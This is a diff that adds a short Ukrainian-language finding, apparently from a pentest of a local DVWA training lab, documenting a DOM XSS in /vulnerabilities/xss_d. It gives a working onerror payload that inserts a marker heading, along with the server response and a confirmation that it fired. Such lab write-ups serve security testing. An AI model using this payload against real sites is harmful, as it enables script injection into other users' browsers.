@@ -1,0 +1,11 @@
+# В6. DOM XSS (CWE-79, OWASP A03:2021) — /vulnerabilities/xss_d
+# Ціль: http://127.0.0.1:8080 (стенд Docker Compose, сервіс dvwa, Apache/www-data). Дані синтетичні.
+
+=== ЗАПИТ ===
+GET /vulnerabilities/xss_d/?default=<img src=x onerror="document.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS6 FIRED</h1>')">
+
+=== ВІДПОВІДЬ СЕРВЕРА (код 200), фрагмент ===
+Параметр default потрапляє в DOM через document.write; обробник onerror виконується, додаючи у сторінку елемент <h1 id=xsspoc>XSS6 FIRED</h1>.
+
+=== ОЗНАКА ЕКСПЛУАТАЦІЇ ===
+У браузері з'явився елемент #xsspoc (onerror спрацював: True).
